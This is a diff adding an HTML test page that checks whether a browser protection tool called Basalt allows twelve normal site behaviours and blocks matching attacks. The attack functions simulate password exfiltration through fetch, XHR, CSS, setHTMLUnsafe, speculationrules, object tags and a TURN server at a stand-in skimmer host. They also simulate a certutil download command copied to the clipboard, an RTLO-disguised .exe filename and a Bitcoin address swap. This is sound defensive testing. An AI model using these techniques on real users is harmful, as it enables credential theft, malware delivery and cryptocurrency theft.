@@ -1,0 +1,743 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <title>Basalt 擴充實測矩陣（第四輯：12 大現代框架與高階旁路實測 · 編號 33–44）</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Inter", "Noto Sans TC", sans-serif;
+      background: #1C1D20;
+      color: #D8DCE2;
+      max-width: 960px;
+      margin: 28px auto;
+      padding: 0 22px 68px;
+      line-height: 1.55;
+      color-scheme: dark;
+    }
+    h1 { font-size: 20px; margin-bottom: 6px; }
+    .sub { color: #949BA6; font-size: 13px; margin-bottom: 16px; }
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 10px;
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 13px 16px;
+      margin-bottom: 16px;
+    }
+    .summary-status {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 13px;
+      font-weight: 600;
+      color: #92B9A1;
+    }
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(430px, 1fr));
+      gap: 12px;
+    }
+    .site-card {
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 14px 16px;
+    }
+    .site-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 6px;
+    }
+    h3 { font-size: 14px; font-weight: 600; color: #DFE3E8; }
+    .badge {
+      font-size: 11px;
+      padding: 2px 7px;
+      border-radius: 4px;
+      background: rgba(91, 122, 146, 0.16);
+      color: #8CA8BF;
+      white-space: nowrap;
+    }
+    p { font-size: 12px; color: #949BA6; margin-bottom: 8px; }
+    input[type="text"], input[type="password"], textarea {
+      background: #18191C;
+      border: 1px solid #2F3238;
+      color: #D8DCE2;
+      padding: 4px 8px;
+      border-radius: 5px;
+      font-size: 11.5px;
+      margin-right: 6px;
+      margin-bottom: 7px;
+      width: 155px;
+      font-family: inherit;
+    }
+    code.inline-box {
+      display: inline-block;
+      background: #18191C;
+      border: 1px solid #2C2F36;
+      padding: 3px 7px;
+      border-radius: 4px;
+      font-size: 11px;
+      color: #A6C0D6;
+      margin-bottom: 7px;
+    }
+    .btns { display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 6px; }
+    button {
+      background: #5B7A92;
+      color: #F2F4F7;
+      border: 1px solid transparent;
+      border-radius: 6px;
+      padding: 5px 11px;
+      font-size: 12px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+    button.ghost {
+      background: #1E2024;
+      border-color: #32363D;
+      color: #C8CDD5;
+    }
+    .out {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 11.5px;
+      color: #92B9A1;
+      min-height: 18px;
+    }
+  </style>
+</head>
+<body>
+  <h1>十二大現代框架與高階旁路防禦實測矩陣（網站 33–44）</h1>
+  <p class="sub">專精檢驗 React 空表單水合、ES6 class extends WebSocket／RTCPeerConnection 靜態 API、GSAP WebIDL 與 PutForwards、Chrome 124+ setHTMLUnsafe、ERP XML Document、PWA ServiceWorker、BroadcastChannel、舊版 execCommand、RTLO 轉檔、DOM replaceWith、BTC Bech32 與 WebRTC TURN 隱蔽通道（累計 44 大網站、88 項雙向實測）。</p>
+
+  <div class="top-bar">
+    <button id="btn-run-all-wave4" type="button">一鍵執行全部 12 大網站（第一階段 12 項日常相容 ＋ 第二階段 12 項高階攻擊，共 24 項）</button>
+    <div id="global-matrix-wave4-summary" class="summary-status">等待執行（0 / 12 網站完成）</div>
+  </div>
+
+  <div class="grid">
+    <!-- Site 33: React 18/19 Controlled Empty Input Hydration -->
+    <div class="site-card">
+      <div class="site-head"><h3>33. React / Next.js 現代會員登入頁</h3><span class="badge">React Controlled Input</span></div>
+      <p>正常：React 初始化掛載空密碼框 value="" 並讀取追蹤器後發送跨站遙測零誤攔；攻擊：使用者實際輸入密碼後遭讀取並跨站 POST。</p>
+      <input id="s33-react-pwd" type="password" name="react_pwd" value="" placeholder="React 受控密碼欄" />
+      <div class="btns"><button id="btn-s33" class="ghost" type="button">單獨測試 React 登入頁</button></div>
+      <div id="out-s33" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 34: Slack / Discord / Miro ES6 Subclassing & WebRTC Static API -->
+    <div class="site-card">
+      <div class="site-head"><h3>34. 即時協作與自訂 WebSocket 子類別站</h3><span class="badge">Slack / Discord / Miro</span></div>
+      <p>正常：ES6 class extends WebSocket / FormData、RTCPeerConnection.generateCertificate 與 EventSource.OPEN 全數相容；攻擊：子類別 CustomFormData 竊資。</p>
+      <form id="s34-form" style="display:inline;"><input id="s34-pwd" type="password" name="ws_pwd" placeholder="協作密碼" value="" /></form>
+      <div class="btns"><button id="btn-s34" class="ghost" type="button">單獨測試 ES6 子類別網站</button></div>
+      <div id="out-s34" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 35: GSAP / Framer Motion Animation & PutForwards CSS -->
+    <div class="site-card">
+      <div class="site-head"><h3>35. GSAP / Framer Motion 互動動畫站</h3><span class="badge">WebIDL / PutForwards</span></div>
+      <p>正常：CSSStyleDeclaration.prototype.getPropertyPriority / item 與 el.style='color:...' 零 Illegal invocation；攻擊：el.style='background:url(...)' 繞過攔截。</p>
+      <input id="s35-pwd" type="password" name="anim_pwd" placeholder="設計師密碼" value="" />
+      <div class="btns"><button id="btn-s35" class="ghost" type="button">單獨測試互動動畫站</button></div>
+      <div id="out-s35" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 36: Chrome 124+ Declarative Shadow DOM (setHTMLUnsafe) -->
+    <div class="site-card">
+      <div class="site-head"><h3>36. 現代 Web Components（setHTMLUnsafe）</h3><span class="badge">Chrome 124+ HTML API</span></div>
+      <p>正常：Element.setHTMLUnsafe 與 ShadowRoot.setHTMLUnsafe 渲染乾淨卡片零異常；攻擊：讀密碼後透過 setHTMLUnsafe 注入跨站圖片外洩。</p>
+      <input id="s36-pwd" type="password" name="wc_pwd" placeholder="元件密碼" value="" />
+      <div id="s36-host" style="margin-bottom:6px;"></div>
+      <div class="btns"><button id="btn-s36" class="ghost" type="button">單獨測試 setHTMLUnsafe</button></div>
+      <div id="out-s36" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 37: Legacy Enterprise ERP / E-Invoice XML SOAP -->
+    <div class="site-card">
+      <div class="site-head"><h3>37. 企業 ERP 與電子發票 XML SOAP 系統</h3><span class="badge">XML Document XHR</span></div>
+      <p>正常：同站 XHR 傳送 XML Document 正常送達；攻擊：讀取 ERP 密碼後將機密包裝進 XML Document 物件經跨站 XHR.send(xmlDoc) 外傳。</p>
+      <input id="s37-pwd" type="password" name="erp_pwd" placeholder="ERP 密碼" value="" />
+      <div class="btns"><button id="btn-s37" class="ghost" type="button">單獨測試 ERP XML 系統</button></div>
+      <div id="out-s37" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 38: Music Streaming & Offline PWA Player -->
+    <div class="site-card">
+      <div class="site-head"><h3>38. 音樂串流與離線 PWA 播放器</h3><span class="badge">Spotify Web / PWA</span></div>
+      <p>正常：乾淨 0 風險分頁請求同站播放清單與呼叫 ServiceWorker 註冊不被 Basalt 誤阻斷；攻擊：高風險異常分頁企圖註冊常駐惡意 ServiceWorker。</p>
+      <div class="btns"><button id="btn-s38" class="ghost" type="button">單獨測試音樂 PWA 站</button></div>
+      <div id="out-s38" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 39: Multi-Tab Trading Workbench (BroadcastChannel) -->
+    <div class="site-card">
+      <div class="site-head"><h3>39. 跨分頁多視窗工作台（廣播接力）</h3><span class="badge">BroadcastChannel</span></div>
+      <p>正常：廣播佈景主題切換訊號後發送跨站公開 API 零誤攔；攻擊：讀取密碼後透過 BroadcastChannel 廣播接力通知他段腳本再跨站偷傳。</p>
+      <input id="s39-pwd" type="password" name="bc_pwd" placeholder="工作台密碼" value="" />
+      <div class="btns"><button id="btn-s39" class="ghost" type="button">單獨測試跨分頁廣播站</button></div>
+      <div id="out-s39" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 40: Legacy Document Editor (execCommand Copy) -->
+    <div class="site-card">
+      <div class="site-head"><h3>40. 舊版文件編輯器與 execCommand 複製</h3><span class="badge">Legacy CMS / Editor</span></div>
+      <p>正常：以舊版 document.execCommand('copy') 複製一般文字段落正常運作；攻擊：聚焦隱藏框放入 certutil 下載指令以 execCommand('copy') 繞過。</p>
+      <div class="btns"><button id="btn-s40" class="ghost" type="button">單獨測試舊版編輯器</button></div>
+      <div id="out-s40" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 41: Online File Compressor & Converter -->
+    <div class="site-card">
+      <div class="site-head"><h3>41. 線上圖片壓縮與格式轉檔工具</h3><span class="badge">TinyPNG / CloudConvert</span></div>
+      <p>正常：以記憶體 Blob 產出 compressed.jpg 與 report.csv 不污染分頁風險；攻擊：透過 showSaveFilePicker 寫入含 RTLO 反轉字元偽裝檔。</p>
+      <div class="btns"><button id="btn-s41" class="ghost" type="button">單獨測試線上轉檔工具</button></div>
+      <div id="out-s41" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 42: Social Short-Video & Masonry Feed (replaceWith / after) -->
+    <div class="site-card">
+      <div class="site-head"><h3>42. 社群短影音與瀑布流貼文動態牆</h3><span class="badge">IG / TikTok / DOM Mutate</span></div>
+      <p>正常：以 replaceWith 與 after 高頻替換 10 張貼文卡片零干擾；攻擊：讀密碼後以 node.replaceWith(speculationrules) 與 node.after(style) 注入外傳。</p>
+      <input id="s42-pwd" type="password" name="feed_pwd" placeholder="社群密碼" value="" />
+      <div class="btns"><button id="btn-s42" class="ghost" type="button">單獨測試社群瀑布流牆</button></div>
+      <div id="out-s42" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 43: Web3 Multi-Chain Explorer (BTC Bech32 Address) -->
+    <div class="site-card">
+      <div class="site-head"><h3>43. Web3 多鏈區塊瀏覽器（BTC / SOL）</h3><span class="badge">Etherscan / Mempool</span></div>
+      <p>正常：反白複製比特幣 Bech32 地址 bc1qar0...5mdq 原樣放行；攻擊：腳本於複製瞬間偷換為駭客比特幣地址 bc1q999...dead 遭即時阻斷。</p>
+      <code id="s43-btc" class="inline-box">bc1qar0srrr7xfkvy5l643lydnw9re59gtzzwf5mdq</code>
+      <div class="btns"><button id="btn-s43" class="ghost" type="button">單獨測試多鏈瀏覽器</button></div>
+      <div id="out-s43" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 44: Localhost Dev / WebRTC TURN & Object Data Guard -->
+    <div class="site-card">
+      <div class="site-head"><h3>44. WebRTC TURN 與 Object 進階通道</h3><span class="badge">TURN / Object Exfil</span></div>
+      <p>正常：乾淨狀態載入同站 object 與建立一般本機 WebRTC 連線正常；攻擊：讀憑證後同時嘗試 WebRTC TURN 使用者名稱夾帶與 object data 外洩。</p>
+      <input id="s44-pwd" type="password" name="dev_pwd" placeholder="開發主控密碼" value="" />
+      <div class="btns"><button id="btn-s44" class="ghost" type="button">單獨測試 TURN 與 Object</button></div>
+      <div id="out-s44" class="out">尚未測試</div>
+    </div>
+  </div>
+
+  <script>
+    const normalState = {};
+    const attackState = {};
+    const diagNotes = {};
+
+    function raceNativeModal(promiseFactory, ms = 120) {
+      return Promise.race([
+        Promise.resolve().then(promiseFactory),
+        new Promise((resolve) => setTimeout(() => resolve('NATIVE_OK'), ms))
+      ]);
+    }
+
+    function renderSiteOut(num, labelNorm, labelProt) {
+      const n = normalState[`s${num}`];
+      const p = attackState[`s${num}`];
+      const note = (!n || !p) && diagNotes[`s${num}`] ? ` (${diagNotes[`s${num}`]})` : '';
+      document.getElementById(`out-s${num}`).textContent = `${labelNorm}=${n} | ${labelProt}=${p}${note}`;
+    }
+
+    // ---------------- Site 33: React Controlled Empty Input Hydration ----------------
+    async function runSite33Normal() {
+      const inp = document.getElementById('s33-react-pwd');
+      // Simulate React 18/19 hydration setting empty "" and reading _valueTracker.getValue()
+      inp.value = '';
+      const _trackedEmpty = inp.value;
+      let sentryBeaconOk = false;
+      try {
+        const r = await fetch('http://localhost:4174/react-hydration-telemetry', {
+          method: 'POST',
+          body: JSON.stringify({ hydrated: true, empty: _trackedEmpty === '' })
+        });
+        sentryBeaconOk = r.ok;
+      } catch {
+        sentryBeaconOk = false;
+      }
+      normalState.s33 = sentryBeaconOk;
+    }
+
+    async function runSite33Attack() {
+      const inp = document.getElementById('s33-react-pwd');
+      inp.value = 'real-user-react-password';
+      inp.dispatchEvent(new Event('input', { bubbles: true }));
+      const _skimmed = inp.value;
+      let blocked = false;
+      try {
+        await fetch('http://localhost:4174/react-skimmer-drop', { method: 'POST', body: 'p=opaque' });
+      } catch {
+        blocked = true;
+      }
+      attackState.s33 = blocked;
+      renderSiteOut(33, 'React空密碼水合遙測放行', '填入密碼後跨站竊取攔截');
+    }
+
+    // ---------------- Site 34: ES6 Subclassing & WebRTC Static API ----------------
+    class CustomFormData34 extends FormData {
+      customTag() {
+        return 'ok-fd';
+      }
+    }
+    async function runSite34Normal() {
+      class ReconnectingSocket extends WebSocket {
+        customPing() {
+          return 'ok-ws';
+        }
+      }
+      const fd = new CustomFormData34();
+      const fdOk = fd instanceof CustomFormData34 && fd instanceof FormData && fd.customTag() === 'ok-fd';
+      const esStaticOk = EventSource.OPEN === 1 && EventSource.CONNECTING === 0;
+      const wsStaticOk = WebSocket.OPEN === 1 && typeof ReconnectingSocket.prototype.customPing === 'function';
+      let rtcCertOk = false;
+      try {
+        if (typeof RTCPeerConnection.generateCertificate === 'function') {
+          const cert = await RTCPeerConnection.generateCertificate({ name: 'ECDSA', namedCurve: 'P-256' });
+          rtcCertOk = Boolean(cert);
+        } else {
+          rtcCertOk = true;
+        }
+      } catch {
+        rtcCertOk = false;
+      }
+      normalState.s34 = fdOk && esStaticOk && wsStaticOk && rtcCertOk;
+      diagNotes.s34 = `fd=${fdOk},es=${esStaticOk},ws=${wsStaticOk},cert=${rtcCertOk}`;
+    }
+
+    async function runSite34Attack() {
+      const pwd = document.getElementById('s34-pwd');
+      pwd.value = 'slack-ws-secret-2026';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const fd = new CustomFormData34(document.getElementById('s34-form'));
+      let blocked = false;
+      try {
+        await fetch('http://localhost:4174/custom-fd-steal', { method: 'POST', body: fd });
+      } catch {
+        blocked = true;
+      }
+      attackState.s34 = blocked;
+      renderSiteOut(34, 'ES6子類別與靜態API全相容', '子類別FormData跨站竊資攔截');
+    }
+
+    // ---------------- Site 35: GSAP / Framer Motion & PutForwards CSS ----------------
+    async function runSite35Normal() {
+      const box = document.createElement('div');
+      box.style = 'color: rgb(146, 185, 161); opacity: 0.9;';
+      CSSStyleDeclaration.prototype.setProperty.call(box.style, 'transform', 'translateX(4px)', 'important');
+      const prio = CSSStyleDeclaration.prototype.getPropertyPriority.call(box.style, 'transform');
+      const firstProp = CSSStyleDeclaration.prototype.item.call(box.style, 0);
+      normalState.s35 = prio === 'important' && Boolean(firstProp);
+    }
+
+    async function runSite35Attack() {
+      const pwd = document.getElementById('s35-pwd');
+      pwd.value = 'framer-studio-secret';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const _read = pwd.value;
+
+      const box = document.createElement('div');
+      box.style = 'background-image: url("http://localhost:4174/putforwards-leak?p=12345678901234567890")';
+      const putForwardsBlocked = !box.style.backgroundImage || !box.style.backgroundImage.includes('localhost:4174');
+      attackState.s35 = putForwardsBlocked;
+      renderSiteOut(35, 'WebIDL樣式與動畫讀寫正常', 'PutForwards_el.style竊資攔截');
+    }
+
+    // ---------------- Site 36: Chrome 124+ setHTMLUnsafe ----------------
+    let s36Shadow = null;
+    async function runSite36Normal() {
+      const host = document.getElementById('s36-host');
+      if (!s36Shadow) s36Shadow = host.attachShadow({ mode: 'open' });
+      let normalOk = true;
+      if (typeof host.setHTMLUnsafe === 'function') {
+        const tmp = document.createElement('div');
+        tmp.setHTMLUnsafe('<span class="ok">safe</span>');
+        s36Shadow.setHTMLUnsafe('<span style="font-size:11px;color:#949BA6;">WebComponent OK</span>');
+        normalOk = Boolean(tmp.querySelector('.ok')) && Boolean(s36Shadow.querySelector('span'));
+      }
+      normalState.s36 = normalOk;
+    }
+
+    async function runSite36Attack() {
+      const pwd = document.getElementById('s36-pwd');
+      pwd.value = 'wc-secret-124';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const _read = pwd.value;
+
+      let elBlocked = true;
+      let shBlocked = true;
+      const tmp = document.createElement('div');
+      if (typeof tmp.setHTMLUnsafe === 'function') {
+        tmp.setHTMLUnsafe('<img src="http://localhost:4174/sethtmlunsafe-leak?p=12345678901234567890">');
+        elBlocked = tmp.querySelector('img') === null;
+      }
+      if (s36Shadow && typeof s36Shadow.setHTMLUnsafe === 'function') {
+        s36Shadow.setHTMLUnsafe('<img src="http://localhost:4174/shadow-unsafe-leak?p=12345678901234567890">');
+        shBlocked = s36Shadow.querySelector('img') === null;
+      }
+      attackState.s36 = elBlocked && shBlocked;
+      renderSiteOut(36, 'setHTMLUnsafe正常渲染', 'Element與Shadow_setHTMLUnsafe攔截');
+    }
+
+    // ---------------- Site 37: Legacy ERP XML SOAP ----------------
+    async function runSite37Normal() {
+      const xmlDoc = new DOMParser().parseFromString('<invoice><id>1024</id></invoice>', 'text/xml');
+      const ok = await new Promise((resolve) => {
+        const xhr = new XMLHttpRequest();
+        xhr.open('POST', '/api/login', true);
+        xhr.onload = () => resolve(xhr.status >= 200 && xhr.status < 300);
+        xhr.onerror = () => resolve(false);
+        xhr.send(xmlDoc);
+      });
+      normalState.s37 = ok;
+    }
+
+    async function runSite37Attack() {
+      const pwd = document.getElementById('s37-pwd');
+      pwd.value = 'erp-soap-secret';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const _read = pwd.value;
+
+      const xmlDoc = new DOMParser().parseFromString('<leak><p>opaque</p></leak>', 'text/xml');
+      const xmlBlocked = await new Promise((resolve) => {
+        const xhr = new XMLHttpRequest();
+        xhr.open('POST', 'http://localhost:4174/soap-xml-steal', true);
+        xhr.onload = () => resolve(false);
+        xhr.onerror = () => resolve(true);
+        try {
+          xhr.send(xmlDoc);
+          setTimeout(() => resolve(xhr.status === 0), 80);
+        } catch {
+          resolve(true);
+        }
+      });
+      attackState.s37 = xmlBlocked;
+      renderSiteOut(37, '同站XML_SOAP請求正常', '跨站XML_Document側錄攔截');
+    }
+
+    // ---------------- Site 38: Music Streaming & Offline PWA ----------------
+    async function runSite38Normal() {
+      let swNotBlockedByBasalt = true;
+      if (navigator.serviceWorker && typeof navigator.serviceWorker.register === 'function') {
+        try {
+          await raceNativeModal(() => navigator.serviceWorker.register('/nonexistent-clean-sw.js'));
+        } catch (e) {
+          swNotBlockedByBasalt = !String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      normalState.s38 = swNotBlockedByBasalt;
+    }
+
+    async function runSite38Attack() {
+      // Runs in attackPhase after prior high-risk signals (localTabRiskScore >= 50)
+      let swBlocked = true;
+      if (navigator.serviceWorker && typeof navigator.serviceWorker.register === 'function') {
+        swBlocked = false;
+        try {
+          await navigator.serviceWorker.register('/rogue-persistent-sw.js');
+        } catch (e) {
+          swBlocked = String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      attackState.s38 = swBlocked;
+      renderSiteOut(38, '乾淨PWA不誤擋ServiceWorker', '高風險分頁常駐後門SW攔截');
+    }
+
+    // ---------------- Site 39: Multi-Tab BroadcastChannel ----------------
+    async function runSite39Normal() {
+      const bc = new BroadcastChannel('ui_theme_sync_39');
+      bc.postMessage({ theme: 'graphite' });
+      bc.close();
+      let apiOk = false;
+      try {
+        const r = await fetch('http://localhost:4174/bc-theme-ok', { method: 'POST', body: '{"theme":"dark"}' });
+        apiOk = r.ok;
+      } catch {
+        apiOk = false;
+      }
+      normalState.s39 = apiOk;
+    }
+
+    async function runSite39Attack() {
+      const pwd = document.getElementById('s39-pwd');
+      pwd.value = 'bc-workbench-secret';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const _read = pwd.value;
+
+      const bc = new BroadcastChannel('exfil_relay_39');
+      bc.postMessage({ blob: 'opaque_cipher' });
+      bc.close();
+      let blocked = false;
+      try {
+        await fetch('http://localhost:4174/bc-relay-steal', { method: 'POST', body: 'r=opaque' });
+      } catch {
+        blocked = true;
+      }
+      attackState.s39 = blocked;
+      renderSiteOut(39, '主題廣播與跨站API正常', 'BroadcastChannel接力竊資攔截');
+    }
+
+    // ---------------- Site 40: Legacy Editor (execCommand Copy) ----------------
+    async function runSite40Normal() {
+      const ta = document.createElement('textarea');
+      ta.value = 'Quarterly roadmap notes 2026';
+      document.body.appendChild(ta);
+      ta.focus();
+      ta.select();
+      let execNotBlocked = true;
+      try {
+        document.execCommand('copy');
+      } catch {
+        execNotBlocked = false;
+      }
+      ta.remove();
+      normalState.s40 = execNotBlocked;
+    }
+
+    async function runSite40Attack() {
+      const ta = document.createElement('textarea');
+      ta.value = 'certutil.exe -urlcache -split -f http://dropper.invalid/a.exe C:\\temp\\a.exe';
+      document.body.appendChild(ta);
+      ta.focus();
+      ta.select();
+      const res = document.execCommand('copy');
+      ta.remove();
+      attackState.s40 = res === false;
+      renderSiteOut(40, '舊版execCommand正常複製', 'execCommand_certutil繞過攔截');
+    }
+
+    // ---------------- Site 41: Online File Compressor & RTLO ----------------
+    async function runSite41Normal() {
+      const jpgBlob = new Blob(['fake-jpg'], { type: 'image/jpeg' });
+      const url = URL.createObjectURL(jpgBlob);
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = 'compressed-photo.jpg';
+      a.addEventListener('click', (ev) => ev.preventDefault());
+      a.click();
+      URL.revokeObjectURL(url);
+      normalState.s41 = true;
+    }
+
+    async function runSite41Attack() {
+      let rtloBlocked = true;
+      if (typeof window.showSaveFilePicker === 'function') {
+        rtloBlocked = false;
+        try {
+          await window.showSaveFilePicker({ suggestedName: 'Report_\u202Efdp.exe' });
+        } catch (e) {
+          rtloBlocked = String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      attackState.s41 = rtloBlocked;
+      renderSiteOut(41, '圖片Blob匯出零風險污染', 'Unicode_RTLO反轉偽裝檔攔截');
+    }
+
+    // ---------------- Site 42: Social Feed (replaceWith / after) ----------------
+    async function runSite42Normal() {
+      const holder = document.createElement('div');
+      let cur = document.createElement('span');
+      holder.appendChild(cur);
+      for (let i = 0; i < 10; i++) {
+        const next = document.createElement('span');
+        next.textContent = `post-${i}`;
+        cur.replaceWith(next);
+        cur = next;
+      }
+      normalState.s42 = holder.textContent === 'post-9';
+    }
+
+    async function runSite42Attack() {
+      const pwd = document.getElementById('s42-pwd');
+      pwd.value = 'social-feed-secret';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const _read = pwd.value;
+
+      const holder = document.createElement('div');
+      const stub = document.createElement('span');
+      holder.appendChild(stub);
+      const badSpec = document.createElement('script');
+      badSpec.type = 'speculationrules';
+      badSpec.textContent = JSON.stringify({
+        prefetch: [{ source: 'list', urls: ['http://localhost:4174/replacewith-leak?k=12345678901234567890'] }]
+      });
+      stub.replaceWith(badSpec);
+      const specNeutralized = badSpec.type === 'application/json' || !badSpec.isConnected;
+
+      const badStyle = document.createElement('style');
+      badStyle.textContent = 'body { background: url("http://localhost:4174/after-css-leak?k=12345678901234567890"); }';
+      holder.after(badStyle);
+      const styleCleared = (badStyle.textContent || '') === '';
+      badStyle.remove();
+
+      attackState.s42 = specNeutralized && styleCleared;
+      renderSiteOut(42, 'replaceWith動態牆更新正常', 'replaceWith與after雙注入攔截');
+    }
+
+    // ---------------- Site 43: Web3 Multi-Chain Explorer (BTC Bech32) ----------------
+    async function runSite43Normal() {
+      const btcNode = document.getElementById('s43-btc');
+      const range = document.createRange();
+      range.selectNodeContents(btcNode);
+      const sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+      let ok = false;
+      try {
+        await navigator.clipboard.writeText(btcNode.textContent.trim());
+        ok = true;
+      } catch (e) {
+        ok = !String((e && e.message) || e).includes('Basalt');
+      }
+      sel.removeAllRanges();
+      normalState.s43 = ok;
+    }
+
+    async function runSite43Attack() {
+      const btcNode = document.getElementById('s43-btc');
+      const range = document.createRange();
+      range.selectNodeContents(btcNode);
+      const sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+      let swapBlocked = false;
+      try {
+        await navigator.clipboard.writeText('bc1q9999999999999999999999999999999999dead');
+      } catch (e) {
+        swapBlocked = String((e && e.message) || e).includes('Basalt');
+      }
+      sel.removeAllRanges();
+      attackState.s43 = swapBlocked;
+      renderSiteOut(43, 'BTC_Bech32原地址複製放行', 'BTC地址偷換毒化攔截');
+    }
+
+    // ---------------- Site 44: WebRTC TURN & Object Data Guard ----------------
+    async function runSite44Normal() {
+      let ok = false;
+      try {
+        const pc = new RTCPeerConnection();
+        pc.close();
+        const obj = document.createElement('object');
+        obj.data = '/api/preview.svg';
+        ok = obj.getAttribute('data') === '/api/preview.svg';
+      } catch {
+        ok = false;
+      }
+      normalState.s44 = ok;
+    }
+
+    async function runSite44Attack() {
+      const pwd = document.getElementById('s44-pwd');
+      pwd.value = 'turn-exfil-secret';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const _read = pwd.value;
+
+      let turnBlocked = false;
+      try {
+        const pc = new RTCPeerConnection({
+          iceServers: [
+            {
+              urls: 'turn:relay.skimmer-c2.invalid:443?transport=tcp',
+              username: 'enc_payload_1234567890abcdef123456',
+              credential: 'x'
+            }
+          ]
+        });
+        pc.close();
+      } catch (e) {
+        turnBlocked = String((e && e.message) || e).includes('Basalt');
+      }
+
+      const obj = document.createElement('object');
+      obj.data = 'http://localhost:4174/obj-leak?d=12345678901234567890';
+      const objBlocked = !obj.getAttribute('data') || !obj.data.includes('localhost:4174');
+
+      attackState.s44 = turnBlocked && objBlocked;
+      renderSiteOut(44, '同站Object與乾淨WebRTC正常', 'WebRTC_TURN與Object外洩雙攔截');
+    }
+
+    const normalPhase = [
+      [33, runSite33Normal],
+      [34, runSite34Normal],
+      [35, runSite35Normal],
+      [36, runSite36Normal],
+      [37, runSite37Normal],
+      [38, runSite38Normal],
+      [39, runSite39Normal],
+      [40, runSite40Normal],
+      [41, runSite41Normal],
+      [42, runSite42Normal],
+      [43, runSite43Normal],
+      [44, runSite44Normal]
+    ];
+
+    const attackPhase = [
+      [33, runSite33Attack],
+      [34, runSite34Attack],
+      [35, runSite35Attack],
+      [36, runSite36Attack],
+      [37, runSite37Attack],
+      [38, runSite38Attack],
+      [39, runSite39Attack],
+      [40, runSite40Attack],
+      [41, runSite41Attack],
+      [42, runSite42Attack],
+      [43, runSite43Attack],
+      [44, runSite44Attack]
+    ];
+
+    const singleRunners = {
+      33: async () => { await runSite33Normal(); await runSite33Attack(); },
+      34: async () => { await runSite34Normal(); await runSite34Attack(); },
+      35: async () => { await runSite35Normal(); await runSite35Attack(); },
+      36: async () => { await runSite36Normal(); await runSite36Attack(); },
+      37: async () => { await runSite37Normal(); await runSite37Attack(); },
+      38: async () => { await runSite38Normal(); await runSite38Attack(); },
+      39: async () => { await runSite39Normal(); await runSite39Attack(); },
+      40: async () => { await runSite40Normal(); await runSite40Attack(); },
+      41: async () => { await runSite41Normal(); await runSite41Attack(); },
+      42: async () => { await runSite42Normal(); await runSite42Attack(); },
+      43: async () => { await runSite43Normal(); await runSite43Attack(); },
+      44: async () => { await runSite44Normal(); await runSite44Attack(); }
+    };
+
+    function updateGlobalWave4Summary() {
+      let done = 0;
+      let passed = 0;
+      for (let n = 33; n <= 44; n++) {
+        const k = `s${n}`;
+        if (k in normalState && k in attackState) {
+          done++;
+          if (normalState[k] && attackState[k]) passed++;
+        }
+      }
+      document.getElementById('global-matrix-wave4-summary').textContent =
+        `已完成 ${done} / 12 大網站實測（共 ${done * 2} 項檢查）· 全數通過（正常零誤判＋攻擊全攔截）：${passed} / 12`;
+    }
+
+    for (let n = 33; n <= 44; n++) {
+      document.getElementById(`btn-s${n}`).addEventListener('click', async () => {
+        await singleRunners[n]();
+        updateGlobalWave4Summary();
+      });
+    }
+
+    document.getElementById('btn-run-all-wave4').addEventListener('click', async () => {
+      document.getElementById('global-matrix-wave4-summary').textContent = '正在執行第一階段（網站 33–44 現代框架零誤判驗證）...';
+      for (const [, fn] of normalPhase) {
+        await fn();
+      }
+      document.getElementById('global-matrix-wave4-summary').textContent = '正在執行第二階段（網站 33–44 高階旁路攻擊攔截驗證）...';
+      for (const [, fn] of attackPhase) {
+        await fn();
+        updateGlobalWave4Summary();
+      }
+    });
+  </script>
+</body>
+</html>
